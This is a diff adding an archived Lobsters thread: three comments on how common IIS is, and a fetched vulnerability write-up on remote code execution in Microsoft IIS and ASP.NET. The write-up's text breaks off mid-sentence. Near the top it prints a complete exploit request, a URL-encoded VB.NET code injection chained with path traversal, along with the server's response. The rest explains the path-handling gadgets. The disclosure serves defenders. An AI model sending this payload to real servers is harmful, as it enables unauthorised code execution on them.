@@ -1,0 +1,127 @@
+---
+post:
+  id: lo-dqqbh4
+  source: lobsters
+  title: 'NemesIIS: The Path to RCE in Microsoft IIS'
+  url: https://www.slcyber.io/research/nemesiis-writeup
+  hn_url: https://lobste.rs/s/dqqbh4
+  score: 10
+  author: buherator
+  posted_at: '2026-12-09T08:15:30Z'
+  fetched_at: '2026-12-09T20:09:25Z'
+  article_url: https://www.slcyber.io/research/nemesiis-writeup
+  article_fetch_status: success
+  article_fetched_at: '2026-12-09T20:09:29Z'
+  raw_comment_count: 3
+  tags:
+  - security
+comments:
+- id: lo-06pbxw
+  parent_id: '0'
+  author: hoistbypetard
+  text: Does anyone have a sense for how common IIS is on the open internet these
+    days? The only times I see it anymore, it's in very controlled environments. (This
+    could still be a pain for some of those, to be sure, but it's not as worrisome
+    as a similar thing would be in, say, nginx or apache for the environments I get
+    to observe.)
+  score: 2
+  posted_at: '2026-12-09T15:01:56Z'
+- id: lo-dcwrvp
+  parent_id: '0'
+  author: whjms
+  text: I believe it's used in Citrix, which is pretty widely deployed in corporate
+    environments. We're dealing with this at $work right now, many corporate clients
+    either directly use IIS or have some appliance that uses it indirectly.
+  score: 3
+  posted_at: '2026-12-09T15:58:40Z'
+- id: lo-kc5er5
+  parent_id: '0'
+  author: regulator
+  text: You're correct, it's used in Citrix Storefront, their on-prem offering. Most
+    people (citation needed) these days use DaaS (their PaaS VDI solution), which
+    does not use IIS.
+  score: 1
+  posted_at: '2026-12-09T20:00:46Z'
+article:
+  url: https://www.slcyber.io/research/nemesiis-writeup
+  title: 'NemesIIS: The Path to RCE in Microsoft IIS'
+  fetch_status: success
+  content: |-
+    # NemesIIS: The Path to RCE in Microsoft IIS
+
+    Share on social
+
+    December 9, 2026
+
+    Lorem ipsum
+
+    ### Table of Contents
+
+    > The technical details of this research article was held back due to give defenders time to implement necessary mitigations. A research article was released with a PoC from Vuln Check. As of 23:24:59 UTC, in the wild exploitation was recorded by GreyNoise.  As a result, our team has published the full technical write up to assist defenders in understanding the complete technical details of our finding.
+
+    ### Backstory
+
+    If you're in infosec, you have seen all the 2shell vulnerabilities all over the news. This includes memory corruption in both Apache and Nginx. While a lot of research and effort has been put into these targets, perhaps because it's not fully open source, the IIS + ASP.NET pipeline has not received as much attention. However, my security research 'gut feel' told me that IIS was potentially a very good target, since it's less looked at and has a much larger by-default surface than other web servers, including some truly bizarre behavior - shortnames and ::$INDEX_ALLOCATION, anyone?
+
+    Back in August, I spent a significant amount of time looking at IIS using a combination of manual analysis and GPT 5.6-Sol. The reverse engineering, which historically has been very time-consuming and painful, is now almost trivial. At the time, I didn't find anything crazy worth reporting, but I kept the decompilation on disk.
+
+    Two months later, the frontier has moved significantly. I was invited to privately test the new Daybreak Blue 6 Astra. I immediately felt IIS was worth revisiting with this new model due to the complexity and sheer size of IIS, which I felt Astra was able to handle. With a lot of handholding and direction, Astra and I found some pretty crazy stuff! My journey is detailed below, and I hope you enjoy the ride.
+
+    ### TL;DR
+
+    On a stock Windows machine with IIS + ASP.NET Framework installed, the following request results in a one-shot RCE:
+
+    GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9Chackedhacked%E2%80%9D%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x HTTP/1.1 Host: 10.37.129.3 Connection: close ... HTTP/1.1 200 OK Cache-Control: private Server: Microsoft-IIS/10.0 X-Marker: hackedhacked X-AspNet-Version: 4.0.30319 X-Powered-By: ASP.NET Date: Thu, 26 Nov 2026 08:46:00 GMT Connection: close Content-Length: 0
+
+    It looks a bit insane, huh? Read on to understand why this works.
+
+    ### The Beginning
+
+    To make sure we are on the same page, let's understand how IIS routes requests and how ASP.NET receives them. If you are not familiar with the different families of ASP, there are three language runtimes and frameworks with confusingly similar names out there:
+
+    - Classic ASP- ASP.NET, which runs on the .NET Framework- ASP.NET Core, which runs on .NET Core
+
+    Classic ASP is an ancient technology from the early days. You would write .asp files interspersing HTML and executable code in <% ... %> tags. Classic ASP is now mostly dead and rarely runs in production, and we don't discuss it here.
+
+    ASP.NET is a web framework built on top of the .NET Framework. The .NET Framework itself is both a language runtime which compiles both C# and VB.NET and a collection of base classes for things like Strings and IO. Although the .NET Framework is now feature-frozen, most big applications running on the IIS stack still run on ASP.NET, such as Microsoft Exchange, SharePoint, Sitecore and others. This is the framework we will target in this blog post.
+
+    ASP.NET Core runs on .NET, which is a runtime and library for C#, F# and VB.NET rewritten from the ground up to be platform-agnostic. Whilst ASP.NET applications can only be deployed on IIS without huge workarounds, .NET Core can be deployed in many ways, including the newer lightweight web server Kestrel. The bugs we discuss today only impact ASP.NET and not ASP.NET Core.
+
+    We also need to understand a bit about how the stack parses requests. All HTTP requests first come to HTTP.sys, which is a kernel-level module used to parse the request into structured data. Once the request has been parsed, it gets sent to IIS. Since IIS 7, IIS and ASP.NET run in a shared process where they ferry data back and forth multiple times. Rather than being a clean separation of IIS handing off request data to ASP.NET, ASP.NET will often call back into IIS to do things like path parsing.
+
+    The bugs we discuss today will involve both native IIS code and ASP.NET code itself.
+
+    ### Gadget A: Path Traversal in ASP.NET
+
+    Both IIS and ASP.NET keep many views of the same URL on the request object at the same time. For a simple sample request:
+
+    GET /app/page.aspx/extra?x=1
+
+    IIS passes ASP.NET the following values:
+
+    Request.FilePath - "/app/page.aspx" Request.Path - "/app/page.aspx/extra" Request.PhysicalPath - "C:\inetpub\wwwroot\app\page.aspx"
+
+    It is important that these values agree, as both IIS and ASP.NET often need to make independent routing and authorization decisions based on the same URL. For example, a user might want to block access to /admin at the IIS level:
+
+    <configuration> <location path="admin"> <system.web> <authorization> <deny users="*" /> </authorization> </system.web> </location> </configuration>
+
+    Under this configuration, a request to /admin/Default.aspx would be denied. If IIS sees that the FilePath starts with /foo, but ASP.NET somehow is made to believe it starts with /admin, this could result in an authorization bypass. Creating this confusion has been the subject of many, many IIS bugs in the past.
+
+    ### Legacy Path Handling
+
+    Historically, Windows had lots of issues handling long paths over 260 characters, or paths containing certain banned characters such as < (which had been historically used as a wildcard). While modern Windows today has a much more robust system for handling these paths, the scar tissue of these historical issues is present in .NET Framework in the configuration option Switch.System.IO.UseLegacyPathHandling. For all its path handling, .NET Framework has two different branches, one using older APIs and one using newer APIs, and exposes this switch as a form of backwards compatibility. For a default web.config, Switch.System.IO.UseLegacyPathHandling is true, and the legacy path handling will be used for maximum backwards compatibility. The decision is made based on the HTTP runtime version targeted by this application:
+
+    // mscorlib AppContextDefaultValues if (version <= 40601) { AppContext.DefineSwitchDefault("Switch.System.IO.UseLegacyPathHandling", true); ... }
+
+    If the configuration targets a framework version less than 4.6.2, the legacy handling will be used. Note that this is not the same thing as the actual version of .NET Framework running! It is common to run the latest .NET Framework in production but target an older version for compatibility reasons. It's very common to see something like this:
+
+    <system.web> <compilation debug="true" targetFramework="4.8"/> <httpRuntime targetFramework="4.5"/> </system.web>
+
+    This application uses the latest version 4.8.x to compile the application, but it targets 4.5, so the legacy path handling is turned on. In our experience, a majority of applications either don't specify the targetFramework or keep it less than 4.6.2, leading to the vulnerable legacy path handling behavior we are about to discuss.
+
+    ### Legacy Traversals
+
+    If you have ever looked at one of those blind LFI wordlists, you may have seen a path traversal like /.../.../.../.../. I had never seen this work anywhere, and thought that three-dot traversals like thi
+  error:
+  fetched_at: '2026-12-09T20:09:29Z'
+archived_at: '2026-12-09T20:09:29Z'
